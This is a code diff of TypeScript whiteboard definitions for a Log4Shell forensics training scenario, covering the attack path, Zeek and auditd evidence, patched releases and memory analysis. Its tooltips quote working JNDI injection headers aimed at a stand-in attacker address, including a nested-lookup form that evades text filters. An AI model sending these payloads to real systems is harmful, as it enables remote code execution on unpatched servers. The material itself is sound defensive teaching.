@@ -1,233 +1,138 @@
 import type { Section3DKey } from '@/lib/section-3d-registry';
-import type {
-  TechnicalBoardDescriptor,
-  TechnicalBoardSkeleton,
-} from '@/lib/section-excalidraw-registry';
-import {
-  ARROW_GAP,
-  box,
-  hArrow,
-  hArrowLeft,
-  note,
-  sticky,
-  title,
-  vArrow,
-} from '@/modules/scenarios/dfir-lsass-minidump-comsvcs-sysmon-eid10/excalidraw/helpers';
+import type { TechnicalBoardDescriptor } from '@/lib/section-excalidraw-registry';
+import { Board } from '@/components/excalidraw/board-kit';
 
-const PAL = {
-  amber: '#d97706',
-  amberFill: '#fef3c7',
-  crimson: '#e11d48',
-  crimsonFill: '#ffe4e6',
-  sky: '#0284c7',
-  skyFill: '#e0f2fe',
-  emerald: '#059669',
-  emeraldFill: '#d1fae5',
-  muted: '#64748b',
-} as const;
+const ID = 'log4shell-dfir';
 
-function makeOrthogonalBoard(cfg: {
-  sectionKey: Section3DKey;
-  boardBadge: string;
-  title: string;
-  subtitle: string;
-  chalkHint: string;
-  header: string;
-  footer: string;
-  p: string;
-  r1: [
-    { id: string; label: string; stroke: string; fill: string; tip: TechnicalBoardDescriptor['tooltips'][string] },
-    { id: string; label: string; stroke: string; fill: string; tip: TechnicalBoardDescriptor['tooltips'][string] },
-    { id: string; label: string; stroke: string; fill: string; tip: TechnicalBoardDescriptor['tooltips'][string] },
-  ];
-  a12: { cap: string; stroke: string };
-  a23: { cap: string; stroke: string };
-  a34: { cap: string; stroke: string };
-  a45: { cap: string; stroke: string };
-  r2Right: { id: string; label: string; stroke: string; fill: string; tip: TechnicalBoardDescriptor['tooltips'][string] };
-  r2Mid: { id: string; label: string; stroke: string; fill: string; tip: TechnicalBoardDescriptor['tooltips'][string] };
-  stickyBox: { id: string; label: string; tip: TechnicalBoardDescriptor['tooltips'][string] };
-}): TechnicalBoardDescriptor {
-  const y1 = 92;
-  const h1 = 122;
-  const y2 = 308;
-  const h2 = 128;
-  const b1 = { x: 40, w: 242 };
-  const b2 = { x: b1.x + b1.w + ARROW_GAP, w: 256 };
-  const b3 = { x: b2.x + b2.w + ARROW_GAP, w: 252 };
+/** A map: the request goes in at the top, the server answers outwards in the middle, the evidence lies at the bottom. */
+const briefing = () =>
+  new Board('l4b', 'Log4Shell: one header in, two connections out')
+    .box('client', 'attacker', [40, 90, 260, 110], 'Attacker\n198.51.100.42', ['network', 'Attacker as a client', 'Internet', { address: '198.51.100.42', sends: 'header X-Api-Version' }, 'Sends one web request and then waits. Everything that follows is started by the server inside.'])
+    .box('gw', 'gate', [500, 90, 300, 110], 'EDGE-GW-02\nNginx, text filter', ['network', 'EDGE-GW-02', 'Nginx reverse proxy', { 'plain text': '403', 'nested text': '200' }, 'Compares the header with one fixed text. The nested form is a different text and passes.'])
+    .box('java', 'victim', [1000, 90, 320, 110], 'APP-JVM-01\njava 4418, Log4j 2.14.1', ['process', 'java, PID 4418', 'APP-JVM-01, 10.20.40.22', { library: 'log4j-core 2.14.1', runtime: 'Java 8u181' }, 'The billing service writes the header to its log. The log library evaluates it instead of only writing it.'])
+    .box('jndi', 'code', [1000, 270, 320, 90], 'JndiLookup\nasks that address', ['api', 'JndiLookup.lookup()', 'log4j-core', { calls: 'JndiManager.lookup()', target: '198.51.100.42' }, 'This helper object fetches something from a directory in the network. Here the attacker chose the directory.'])
+    .box('servers', 'attacker', [40, 270, 260, 90], 'LDAP 1389\nHTTP 8888', ['network', 'Two servers of the attacker', '198.51.100.42', { 'port 1389': 'names the class Job', 'port 8888': 'delivers /Job.class' }, 'The first server says what to load and from where. The second one delivers it.'])
+    .box('sh', 'attacker', [1000, 440, 320, 86], '/bin/sh -c id\nPID 5102, UID 1001', ['process', '/bin/sh', 'Child of java', { ppid: '4418', user: 'billing' }, 'The downloaded class starts a shell with the rights of the service account.'])
+    .box('logs', 'evidence', [500, 440, 300, 86], 'Zeek and auditd\nrecord what happens', ['detect', 'Evidence that a disguise cannot hide', 'Network sensor and host log', { Zeek: 'service ldap_tcp, then a .class file', auditd: 'sh with ppid 4418' }, 'Both record the behaviour of the server. It does not matter how the header was written.'])
+    .note([40, 440, 380, 86], 'Two repairs: Log4j 2.17.1\nand no free way out', 'The firewall FW-EGRESS-01 stops new connections at once. The new library removes the cause: 2.17.1 for Java 8, 2.12.4 for Java 7, 2.3.2 for Java 6.')
+    .link('client', 'gw', '1  header', { tone: 'attacker' })
+    .link('gw', 'java', '2  forwards', { tone: 'gate' })
+    .link('java', 'jndi', '3  evaluates', { tone: 'code' })
+    .link('jndi', 'servers', '4  asks over LDAP, then loads /Job.class over HTTP', { tone: 'attacker' })
+    .link('jndi', 'sh', '5  the class starts a shell', { tone: 'attacker' })
+    .link('sh', 'logs', '6  recorded', { tone: 'evidence' })
+    .done(ID, 'briefing', 'BOARD · OVERVIEW', 'The whole way on one page', 'One request in, two connections out, one shell, and the two logs that record it.', 'Point at a box to read what it does.');
 
-  const tooltips: TechnicalBoardDescriptor['tooltips'] = {
-    [cfg.r1[0].id]: cfg.r1[0].tip,
-    [cfg.r1[1].id]: cfg.r1[1].tip,
-    [cfg.r1[2].id]: cfg.r1[2].tip,
-    [cfg.r2Right.id]: cfg.r2Right.tip,
-    [cfg.r2Mid.id]: cfg.r2Mid.tip,
-    [cfg.stickyBox.id]: cfg.stickyBox.tip,
-  };
+/** Two rows, one per request, with the same three columns. */
+const step1 = () =>
+  new Board('l41', 'Step #1: the same filter, two texts')
+    .text('r1', 40, 74, 'Request 1', 22, '#be123c')
+    .box('t1', 'attacker', [40, 108, 380, 90], '${jndi:ldap://…', ['network', 'Header of request 1', 'X-Api-Version', { text: '${jndi:ldap://198.51.100.42:1389/a}' }, 'The plain form. It contains exactly the text that the filter knows.'], 24)
+    .box('f1', 'gate', [600, 108, 300, 90], 'contains ${jndi: ?\nyes', ['detect', 'Text filter of EDGE-GW-02', 'Nginx configuration', { compares: 'one fixed text', result: 'match' }, 'The filter finds its text and refuses the request.'])
+    .box('o1', 'evidence', [1060, 108, 260, 90], '403\nrequest ends here', ['network', 'HTTP 403', 'Nginx access.log', { time: '09:54:41 UTC' }, 'The server never sees this request. The log line still shows that somebody tried.'])
+    .text('r2', 40, 226, 'Request 2', 22, '#be123c')
+    .box('t2', 'attacker', [40, 260, 380, 90], '${${lower:j}ndi:ldap://…', ['network', 'Header of request 2', 'X-Api-Version', { text: '${${lower:j}ndi:ldap://198.51.100.42:1389/a}', inner: '${lower:j} means the letter j' }, 'The same order in a roundabout way. The word jndi does not appear in it.'], 24)
+    .box('f2', 'gate', [600, 260, 300, 90], 'contains ${jndi: ?\nno', ['detect', 'Text filter of EDGE-GW-02', 'Nginx configuration', { compares: 'one fixed text', result: 'no match' }, 'The filter reads characters and does not evaluate them. So it finds nothing.'])
+    .box('o2', 'victim', [1060, 260, 260, 90], 'goes on to\nAPP-JVM-01', ['network', 'Forwarded to port 8080', 'Nginx access.log', { status: '200, from the service', time: '09:55:01 UTC' }, 'The request reaches the billing service, which answers with 200 later. The status is not a verdict of the filter. Log4j works out the inner part and gets the forbidden text.'])
+    .note([40, 410, 600, 100], 'ET rule 2034647 has the same limit:\nit also looks for the literal text', 'The public Suricata rule matches ${jndi:ldap:// in HTTP. It is useful for counting scans, but no hit does not prove that nothing came through.')
+    .box('crs', 'evidence', [720, 410, 600, 100], 'CRS rule 1005 recognises ${ inside ${\nIt was not enabled here', ['detect', 'Rule 1005', 'OWASP Core Rule Set', { looks: 'for nested expressions', today: 'rule 944150' }, 'This rule looks at the form of the text and not only at one word. Even so, a filter remains only a first layer.'])
+    .link('t1', 'f1', 'compare', { tone: 'gate' })
+    .link('f1', 'o1', 'refuse', { tone: 'attacker' })
+    .link('t2', 'f2', 'compare', { tone: 'gate' })
+    .link('f2', 'o2', 'forward', { tone: 'victim' })
+    .done(ID, 'step-1', 'BOARD · STEP #1', 'Why the second request passes', 'The filter compares characters. Log4j evaluates them. This difference is the gap.', 'Compare the two rows from left to right.');
 
-  const skeletons: TechnicalBoardSkeleton[] = [
-    title(40, 12, cfg.header),
-    box({ id: cfg.r1[0].id, x: b1.x, y: y1, w: b1.w, h: h1, label: cfg.r1[0].label, stroke: cfg.r1[0].stroke, fill: cfg.r1[0].fill }),
-    ...hArrow({ id: `${cfg.p}-a1`, fromId: cfg.r1[0].id, toId: cfg.r1[1].id, fromRight: b1.x + b1.w, toLeft: b2.x, midY: y1 + h1 / 2, caption: cfg.a12.cap, stroke: cfg.a12.stroke }),
-    box({ id: cfg.r1[1].id, x: b2.x, y: y1, w: b2.w, h: h1, label: cfg.r1[1].label, stroke: cfg.r1[1].stroke, fill: cfg.r1[1].fill }),
-    ...hArrow({ id: `${cfg.p}-a2`, fromId: cfg.r1[1].id, toId: cfg.r1[2].id, fromRight: b2.x + b2.w, toLeft: b3.x, midY: y1 + h1 / 2, caption: cfg.a23.cap, stroke: cfg.a23.stroke }),
-    box({ id: cfg.r1[2].id, x: b3.x, y: y1, w: b3.w, h: h1, label: cfg.r1[2].label, stroke: cfg.r1[2].stroke, fill: cfg.r1[2].fill }),
-    ...vArrow({ id: `${cfg.p}-a3`, fromId: cfg.r1[2].id, toId: cfg.r2Right.id, midX: b3.x + b3.w / 2, fromBottom: y1 + h1, toTop: y2, caption: cfg.a34.cap, stroke: cfg.a34.stroke, captionOffsetX: 16 }),
-    sticky({ id: cfg.stickyBox.id, x: 40, y: y2, w: 350, h: h2, label: cfg.stickyBox.label }),
-    box({ id: cfg.r2Mid.id, x: b2.x, y: y2, w: b2.w, h: h2, label: cfg.r2Mid.label, stroke: cfg.r2Mid.stroke, fill: cfg.r2Mid.fill }),
-    ...hArrowLeft({ id: `${cfg.p}-a4`, fromId: cfg.r2Right.id, toId: cfg.r2Mid.id, fromLeft: b3.x, toRight: b2.x + b2.w, midY: y2 + h2 / 2, caption: cfg.a45.cap, stroke: cfg.a45.stroke }),
-    box({ id: cfg.r2Right.id, x: b3.x, y: y2, w: b3.w, h: h2, label: cfg.r2Right.label, stroke: cfg.r2Right.stroke, fill: cfg.r2Right.fill }),
-    note(40, 464, cfg.footer, PAL.muted),
-  ];
+/** A call stack from top to bottom, with the state of the text beside every call. */
+const step2 = () => {
+  const b = new Board('l42', 'Step #2: from a text to a connection');
+  const rows = [
+    ['conv', 'MessagePatternConverter.format()', 'raw', '${${lower:j}ndi:ldap://198.51.100.42:1389/a}', 'finds "${"', 'Writes the text of a log message. In 2.14.1 it first searches the message for "${". This search is the mistake.'],
+    ['sub', 'StrSubstitutor.replace()', 'plain', '${jndi:ldap://198.51.100.42:1389/a}', 'inner part solved', 'Replaces expressions by their values, from the inside to the outside. The disguise disappears inside this call. The next two calls also happen before it returns.'],
+    ['int', 'Interpolator.lookup()', 'key', 'key jndi  →  object JndiLookup', 'table entry found', 'Takes the word before the colon and looks it up in the table strLookupMap. The table says which helper is responsible.'],
+    ['jndi', 'JndiLookup.lookup()', 'net', 'LDAP to 198.51.100.42, port 1389', 'connection opens', 'Hands the address to JndiManager. Java opens the connection to the server named in the text.'],
+  ] as const;
+  rows.forEach(([id, name, vid, value, mark, why], i) => {
+    const y = 84 + i * 118;
+    b.box(id, 'code', [40, y, 440, 70], name, ['api', name, 'log4j-core 2.14.1', { result: mark }, why]);
+    b.box(vid, i === 3 ? 'attacker' : 'plain', [700, y, 620, 70], value, ['memory', 'Text at this point', 'java, PID 4418', { value }, `State of the text during ${name}: ${mark}.`]);
+    b.link(id, vid, mark, { tone: 'code' });
+    if (i) b.link(rows[i - 1][0], id, 'calls', { tone: 'code' });
+  });
+  return b
+    .note([40, 540, 1130, 48], 'The log file has no line of this request yet, but Zeek already has the search for a in ldap_search.log.', 'Log4j builds the whole line in memory before it writes it. Zeek writes the search as soon as it is answered. The entry in conn.log follows when the connection ends.')
+    .done(ID, 'step-2', 'BOARD · STEP #2', 'Four calls in one process', 'Left: the calls in the source code of 2.14.1. Right: what has become of the text at each point.', 'Read from top to bottom.');
+};
 
-  return {
-    scenarioId: 'log4shell-dfir',
-    sectionKey: cfg.sectionKey,
-    boardBadge: cfg.boardBadge,
-    title: cfg.title,
-    subtitle: cfg.subtitle,
-    chalkHint: cfg.chalkHint,
-    tooltips,
-    skeletons,
-  };
-}
+/** A conversation between two sides: two questions from the inside, two answers from the outside. */
+const step3 = () =>
+  new Board('l43', 'Step #3: the server fetches the foreign code itself')
+    .text('in', 40, 72, 'inside: APP-JVM-01', 20, '#0369a1')
+    .text('out', 860, 72, 'outside: 198.51.100.42', 20, '#be123c')
+    .box('ask', 'victim', [40, 106, 380, 110], 'java, PID 4418\nJava 8u181', ['process', 'java, PID 4418', 'Java 8u181', { asks: 'object a over LDAP' }, 'The process opens this connection itself. For the firewall it looks like ordinary outbound traffic.'])
+    .box('ldap', 'attacker', [860, 106, 460, 110], 'LDAP server, port 1389\nclass name and javaCodeBase', ['network', 'LDAP answer', 'port 1389', { class: 'Job', javaCodeBase: 'http://198.51.100.42:8888/' }, 'The answer does not contain the object. It names a class and the web address where Java can load it.'])
+    .box('load', 'victim', [40, 262, 380, 100], 'java, PID 4418\nloads and runs the class', ['process', 'Loading a class from outside', 'Java 8u181', { allowed: 'up to 8u190', refused: 'by default from 8u191 on' }, 'Old versions trust the address in the answer. Newer ones refuse, but attackers then use classes that are already installed.'])
+    .box('http', 'attacker', [860, 262, 460, 100], 'HTTP server, port 8888\n/Job.class', ['network', 'Class file', 'port 8888', { file: '/Job.class, 1274 bytes', 'User-Agent': 'Java/1.8.0_181' }, 'An ordinary web download. Zeek writes it to http.log, together with the User-Agent of Java.'])
+    .box('sh', 'attacker', [40, 410, 380, 72], '/bin/sh -c id, PID 5102', ['process', '/bin/sh', 'Child of PID 4418', { user: 'billing, UID 1001' }, 'The class starts a shell. The command id only prints the account and proves that commands work.'])
+    .box('audit', 'evidence', [860, 410, 460, 72], 'auditd: syscall=59\nppid=4418  comm="sh"', ['detect', 'auditd', 'audit.log on APP-JVM-01', { syscall: '59, execve', ppid: '4418' }, 'The record holds the number of the parent, not its name. The process list tells that 4418 is java.'])
+    .link('ask', 'ldap', 'question: object a', { at: 0.32, tone: 'victim' })
+    .text('b1', 520, 150, 'answer: fetch class Job', 20, '#be123c')
+    .link('load', 'http', 'GET /Job.class', { at: 0.32, tone: 'victim' })
+    .text('b2', 540, 303, '200, the class file', 20, '#be123c')
+    .link('ldap', 'ask', '', { at: 0.78, tone: 'attacker' })
+    .link('http', 'load', '', { at: 0.8, tone: 'attacker' })
+    .link('ask', 'load', 'follows the answer', { tone: 'victim' })
+    .link('load', 'sh', 'starts', { tone: 'attacker' })
+    .link('sh', 'audit', 'is recorded', { tone: 'evidence' })
+    .note([40, 512, 1130, 48], 'Every connection starts inside. Nobody has to break in from outside.', 'A firewall that only looks at inbound connections sees nothing unusual. This is why step 4 closes the way out.')
+    .done(ID, 'step-3', 'BOARD · STEP #3', 'Question, answer, download, shell', 'Every connection starts inside. Nobody has to break in from outside.', 'Follow the arrows from the top left.');
+
+/** A row of releases, and below it the order of work. */
+const step4 = () => {
+  const b = new Board('l44', 'Step #4: which release repaired what');
+  const releases = [
+    ['r14', '2.14.1', 'searches\nevery message', 'attacker', 'All versions from 2.0-beta9 to 2.14.1 evaluate expressions in logged messages by default, except the repair releases for older Java versions (from 2.3.1 and from 2.12.2).'],
+    ['r15', '2.15.0', 'message lookups\noff by default', 'gate', 'First repair. It was incomplete for some configurations, which became CVE-2021-45046.'],
+    ['r16', '2.16.0', 'message lookups\nremoved, JNDI off', 'gate', 'The function that made the attack possible is gone from the code, and JNDI is disabled by default.'],
+    ['r170', '2.17.0', 'no LDAP\nin JNDI', 'gate', 'JNDI no longer accepts LDAP addresses. The release also repairs an endless recursion, CVE-2021-45105.'],
+    ['r171', '2.17.1', 'target version\nfor Java 8', 'evidence', 'Repairs one more flaw in the JDBC appender, CVE-2021-44832. CISA names 2.12.4 for Java 7 and 2.3.2 for Java 6.'],
+  ] as const;
+  releases.forEach(([id, v, what, tone, why], i) => {
+    b.box(id, tone, [40 + i * 264, 90, 224, 130], `${v}\n${what}`, ['note', `Log4j ${v}`, 'Apache release', { change: what.replace('\n', ' ') }, why]);
+    if (i) b.link(releases[i - 1][0], id);
+  });
+  return b
+    .text('order', 40, 262, 'Order of work on a server that was already attacked', 24, '#1e293b')
+    .box('deny', 'evidence', [40, 320, 284, 130], '1  FW-EGRESS-01\ndeny outbound\nby default', ['network', 'Outbound rule', 'FW-EGRESS-01', { default: 'deny', allowed: 'only listed targets' }, 'Stops new connections at once, even while the old library is running. Cut open connections as well. A list of forbidden ports is not enough, because the attacker chooses the port.'])
+    .box('memory', 'evidence', [372, 320, 284, 130], '2  Save the memory\nof PID 4418\nas evidence', ['process', 'Memory of java, PID 4418', 'gcore', { why: 'the rebuild destroys it' }, 'The foreign class exists only in this memory. What is lost first is saved first.'])
+    .box('build', 'evidence', [704, 320, 284, 130], '3  New image\nLog4j 2.17.1, new\npasswords and keys', ['process', 'Rebuild of APP-JVM-01', 'PID 6230', { library: 'log4j-core 2.17.1', secrets: 'all replaced' }, 'Foreign code ran on this server. An update alone would leave everything that this code may have changed.'])
+    .box('proof', 'evidence', [1036, 320, 284, 130], '4  Same header again\nno new entry\nEGRESS-DENY', ['detect', 'Proof of the repair', 'FW-EGRESS-01 and version', { 'EGRESS-DENY': 'no new entry', version: '2.17.1' }, 'Send the test header again. The firewall must not report a new attempt. The unchanged text in the log is not enough: the old version also leaves it when the firewall blocks the lookup.'])
+    .link('deny', 'memory', undefined, { tone: 'evidence' })
+    .link('memory', 'build', undefined, { tone: 'evidence' })
+    .link('build', 'proof', undefined, { tone: 'evidence' })
+    .note([40, 486, 1130, 48], 'For a new project take a current release. 2.17.1 is the oldest one that repairs all four flaws.', 'This holds for Java 8. For Java 7 the version is 2.12.4, for Java 6 it is 2.3.2.')
+    .done(ID, 'step-4', 'BOARD · STEP #4', 'Repair in the right order', 'Top: what each release changed. Bottom: what to do on a server that was already attacked.', 'Point at a release to read what it changed.');
+};
+
+/** Two columns with the same rows. The middle says whether they are equal. */
+const memory = () =>
+  new Board('l4m', 'Memory: the same table in two processes')
+    .box('p1', 'attacker', [40, 84, 440, 80], 'java, PID 4418\nlog4j-core 2.14.1', ['process', 'java, PID 4418', 'Before the rebuild', { library: 'log4j-core 2.14.1' }, 'The attacked process. Its memory is saved before the server is rebuilt.'])
+    .box('p2', 'evidence', [880, 84, 440, 80], 'java, PID 6230\nlog4j-core 2.17.1', ['process', 'java, PID 6230', 'After the rebuild', { library: 'log4j-core 2.17.1' }, 'The same service after the repair. It serves as the clean example.'])
+    .box('k1', 'attacker', [40, 224, 440, 90], 'strLookupMap: key jndi\n6A 00 6E 00 64 00 69 00', ['memory', 'Key jndi', '0xC1A3F5D8, Java heap', { bytes: '6A 00 6E 00 64 00 69 00', text: 'jndi, two bytes per letter' }, 'The table connects a word with a helper object. This entry makes the attack possible. It is normal for 2.14.1 and no trace of the attacker.'])
+    .box('k2', 'evidence', [880, 224, 440, 90], 'strLookupMap: no key jndi\nother keys are the same', ['memory', 'Missing key', '0xC1B22E10, Java heap', { 'still there': 'lower, upper, date, env', missing: 'jndi' }, 'The new version adds this key only when an administrator enables it with a system property.'])
+    .box('u1', 'attacker', [40, 374, 440, 90], 'text in the heap:\nhttp://198.51.100.42:8888/', ['memory', 'Address of the foreign class', '0xC2F07B40, Java heap', { source: 'javaCodeBase of the LDAP answer' }, 'This text is a trace of the attacker. It names the server from which the class came.'])
+    .box('u2', 'evidence', [880, 374, 440, 90], 'this text is not found', ['memory', 'Clean process', 'Java heap', { result: 'no hit' }, 'The new process never asked for an object, so it never received this address.'])
+    .link('p1', 'p2', 'compare')
+    .link('k1', 'k2', 'differs: shows the weakness', { tone: 'code' })
+    .link('u1', 'u2', 'differs: shows the attack', { tone: 'attacker' })
+    .note([40, 496, 1130, 48], 'Save the memory of the running process first, for example with gcore. A rebuild destroys it.', 'The address of the foreign class exists only in the memory of the attacked process and in the network records.')
+    .done(ID, 'memory-forensics', 'BOARD · MEMORY', 'Two processes, two differences', 'One difference explains why the attack was possible. The other proves that it happened.', 'Read each row from left to right.');
 
 export const LOG4SHELL_TECHNICAL_BOARDS: Partial<Record<Section3DKey, TechnicalBoardDescriptor>> = {
-  briefing: makeOrthogonalBoard({
-    sectionKey: 'briefing',
-    boardBadge: 'WHITEBOARD #0 · END-TO-END LOG4SHELL DFIR',
-    title: 'CVE-2021-44228: Header Logging -> JndiLookup -> Zeek/auditd -> 2.17.1+ Airlock',
-    subtitle: 'Full forensic telemetry from edge Nginx ingress to CISA ED 22-02 containment',
-    chalkHint: 'Hover any chalk box for protocols, JAR versions, and evasion-proof detection rules.',
-    header: 'LOG4SHELL (CVE-2021-44228) · FULL INGRESS-TO-EGRESS DFIR CHAIN',
-    footer: 'Primary Sources: NVD/Apache CVE-2021-44228, CISA ED 22-02, Swiss NCSC (GOVCERT.ch)',
-    p: 'l4b',
-    r1: [
-      { id: 'l4b-ing', label: 'EDGE-GW-02 Nginx\nUntrusted Header\nSuricata SID 2034649', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'memory', title: 'Edge HTTP Access Log', module: 'Nginx / WAF', fields: [{ key: 'Header', value: 'X-Api-Version' }], explain: 'Records inbound lookup probes while warning that nested obfuscation can evade regex.' } },
-      { id: 'l4b-jar', label: 'APP-JVM-01 (4418)\nlog4j-core-2.14.1\nJndiLookup Active', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'api', title: 'MessagePatternConverter Flaw', module: 'log4j-core', fields: [{ key: 'Setting', value: 'formatMsgNoLookups=false' }], explain: 'Evaluates untrusted log text as an active JNDI directory lookup.' } },
-      { id: 'l4b-eg', label: 'Outbound TCP/1389\nZeek LDAP Alert +\nauditd java -> sh', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Evasion-Resistant Detection', module: 'Zeek + Linux auditd', fields: [{ key: 'Syscall', value: 'execve (ppid=java)' }], explain: 'Behavioral egress + child shell telemetry beats every header obfuscation trick.' } },
-    ],
-    a12: { cap: 'Forwards HTTP', stroke: PAL.amber },
-    a23: { cap: 'InitialContext.lookup', stroke: PAL.crimson },
-    a34: { cap: 'CISA ED 22-02', stroke: PAL.emerald },
-    a45: { cap: 'Verify Clean', stroke: PAL.emerald },
-    r2Right: { id: 'l4b-fw', label: 'Egress Airlock\nDeny TCP 389/636\n1389/1099 Outbound', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Zero-Trust Server Egress', module: 'DMZ Firewall', fields: [{ key: 'Policy', value: 'Default-deny directory egress' }], explain: 'Immediately cuts off remote directory lookups from application tiers.' } },
-    r2Mid: { id: 'l4b-fix', label: 'Log4j 2.17.1+ +\nSBOM Fat-JAR Scan\n+ Clean Re-Image', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Permanent Eradication', module: 'Apache Log4j 2.17.1+', fields: [{ key: 'Change', value: 'Message lookups removed' }], explain: 'Upgrades every nested JAR, rebuilds breached hosts, and rotates secrets.' } },
-    stickyBox: { id: 'l4b-note', label: 'DFIR PRIORITY:\nWAF regexes miss nested\nobfuscation — Zeek 1389\n+ auditd java->sh win!', tip: { kind: 'note', title: 'Behavioral Detection Advantage', module: 'SOC Playbook', fields: [{ key: 'Pair', value: 'Egress + Process Lineage' }], explain: 'Confirm real exploitation vs benign scanning using outbound network + host execve.' } },
-  }),
-
-  'step-1': makeOrthogonalBoard({
-    sectionKey: 'step-1',
-    boardBadge: 'WHITEBOARD #1 · INGRESS ACCESS LOGS & WAF LIMITS',
-    title: 'Edge HTTP Header Telemetry & Why Regex WAF Alone Is Insufficient',
-    subtitle: 'Capturing inbound indicators cleanly while recognizing nested substitution evasion',
-    chalkHint: 'Hover boxes for Nginx, Suricata SID 2034649, and OWASP CRS details.',
-    header: 'STEP 1 · UNTRUSTED HTTP HEADER INGRESS & SURICATA SID 2034649',
-    footer: 'Reference: GOVCERT.ch Log4Shell Analysis & OWASP CRS 944150',
-    p: 'l41',
-    r1: [
-      { id: 'l41-req', label: 'External Client\n198.51.100.42\nCrafted Header', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'network', title: 'Unauthenticated HTTP Request', module: 'TCP/443', fields: [{ key: 'Fields', value: 'User-Agent / X-Api-Version' }], explain: 'Any logged untrusted HTTP field can reach vulnerable Log4j2.' } },
-      { id: 'l41-ngx', label: 'Nginx / Suricata\nSID 2034649 +\nOWASP CRS 944150', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Edge Visibility', module: 'EDGE-GW-02', fields: [{ key: 'Role', value: 'Early Tripwire + Forensics' }], explain: 'Preserves full request headers and source IPs for hunting.' } },
-      { id: 'l41-ev', label: 'Nested Obfuscation\nBypasses Naive\nStatic WAF Regex', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'memory', title: 'Ingress Filter Limitation', module: 'WAF Caveat', fields: [{ key: 'Lesson', value: 'Never rely on WAF alone' }], explain: 'Nested lookups can disguise keywords while still resolving in Log4j2.' } },
-    ],
-    a12: { cap: 'HTTPS Request', stroke: PAL.amber },
-    a23: { cap: 'Obfuscation Risk', stroke: PAL.crimson },
-    a34: { cap: 'Layer Defenses', stroke: PAL.emerald },
-    a45: { cap: 'Correlate Logs', stroke: PAL.emerald },
-    r2Right: { id: 'l41-hunt', label: 'Retrospective Hunt\nQuery Access Logs\n+ Egress Telemetry', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'DFIR Correlation', module: 'SIEM', fields: [{ key: 'Join', value: 'HTTP ts <-> Zeek/auditd ts' }], explain: 'Separates opportunistic scans from actual code execution.' } },
-    r2Mid: { id: 'l41-def', label: 'Defense-in-Depth\nPatch 2.17.1+ +\nEgress Airlock', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Durable Posture', module: 'CISA ED 22-02', fields: [{ key: 'Controls', value: 'Library + Network + Host' }], explain: 'Removes root cause rather than playing regex whack-a-mole.' } },
-    stickyBox: { id: 'l41-note', label: 'INGRESS LESSON:\nLog full headers for\nDFIR, but enforce fixes\nat JVM & Egress!', tip: { kind: 'note', title: 'Layered Security', module: 'Web Defense', fields: [{ key: 'Priority', value: 'Patch + Egress' }], explain: 'WAF rules buy patching time; they do not replace upgrading log4j-core.' } },
-  }),
-
-  'step-2': makeOrthogonalBoard({
-    sectionKey: 'step-2',
-    boardBadge: 'WHITEBOARD #2 · MESSAGEPATTERNCONVERTER & SBOM',
-    title: 'Inside log4j-core-2.14.1: How Log Data Triggers JndiLookup & Fat-JAR Hunting',
-    subtitle: 'Tracing MessagePatternConverter evaluation and finding nested shaded dependencies',
-    chalkHint: 'Hover boxes to inspect vulnerable Log4j2 internals and SBOM hunting steps.',
-    header: 'STEP 2 · LOG4J2 MESSAGEPATTERNCONVERTER & SHADED JAR INVENTORY',
-    footer: 'Reference: Apache Logging Security Advisory CVE-2021-44228',
-    p: 'l42',
-    r1: [
-      { id: 'l42-log', label: 'Java App Logger\nlogger.info(hdr)\nlog4j-core 2.14.1', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'memory', title: 'Vulnerable Library', module: 'PID 4418', fields: [{ key: 'Range', value: '2.0-beta9 to 2.14.1' }], explain: 'Routine diagnostic logging feeds untrusted headers into Log4j2.' } },
-      { id: 'l42-mpc', label: 'MessagePattern\nConverter\nNoLookups=false', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'api', title: 'Recursive Lookup Parser', module: 'log4j-core', fields: [{ key: 'Class', value: 'JndiLookup' }], explain: 'Evaluates lookup syntax inside log messages instead of treating text literally.' } },
-      { id: 'l42-jndi', label: 'InitialContext\n.lookup()\nExternal Directory', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'api', title: 'JNDI Resolution', module: 'javax.naming', fields: [{ key: 'Protocols', value: 'LDAP / RMI / DNS' }], explain: 'Initiates unverified outbound network directory lookups.' } },
-    ],
-    a12: { cap: 'Formats Message', stroke: PAL.crimson },
-    a23: { cap: 'Invokes JNDI', stroke: PAL.crimson },
-    a34: { cap: 'Fleet Inventory', stroke: PAL.sky },
-    a45: { cap: 'Upgrade All', stroke: PAL.emerald },
-    r2Right: { id: 'l42-sbom', label: 'SBOM & Archive Scan\nInspect Fat JARs\nWAR / EAR / Pods', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Deep Dependency Discovery', module: 'TVM / Syft / Trivy', fields: [{ key: 'Target', value: 'Nested log4j-core jars' }], explain: 'Finds hidden shaded copies embedded inside third-party software.' } },
-    r2Mid: { id: 'l42-up', label: 'Target Release\nlog4j-core 2.17.1+\n(2.23+ LTS)', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Fixed Library', module: 'Apache Log4j2', fields: [{ key: 'Status', value: 'Lookups permanently off' }], explain: 'Eliminates CVE-2021-44228 and follow-on CVE-2021-45046.' } },
-    stickyBox: { id: 'l42-note', label: 'SHADED JAR TRAP:\nCheck inside WAR/EAR\nand vendor appliances\nfor hidden log4j-core!', tip: { kind: 'note', title: 'Complete Coverage', module: 'Vulnerability Management', fields: [{ key: 'Method', value: 'Runtime + Filesystem scan' }], explain: 'Checking source repos alone misses pre-built commercial appliances.' } },
-  }),
-
-  'step-3': makeOrthogonalBoard({
-    sectionKey: 'step-3',
-    boardBadge: 'WHITEBOARD #3 · ZEEK EGRESS & LINUX AUDITD EXECVE',
-    title: 'Evasion-Proof Behavioral Detection: Outbound TCP/1389 + java Spawning Shell',
-    subtitle: 'Confirming active exploitation with zero dependence on HTTP string signatures',
